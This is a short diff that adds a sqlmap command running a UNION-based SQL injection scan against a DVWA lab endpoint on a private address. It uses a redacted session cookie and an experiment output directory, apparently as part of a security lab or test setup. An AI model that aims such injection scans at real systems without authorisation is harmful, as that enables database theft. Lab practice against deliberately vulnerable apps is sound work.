@@ -1,0 +1,5 @@
+sqlmap -u "http://192.168.1.14/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --headers="Host: dvwa.test" \
+  --cookie="PHPSESSID=<REDACTED>; security=low" \
+  --level=1 --risk=1 --technique=U --flush-session --batch \
+  --output-dir="<EXP_DIR>/tool-output/sqlmap_out"
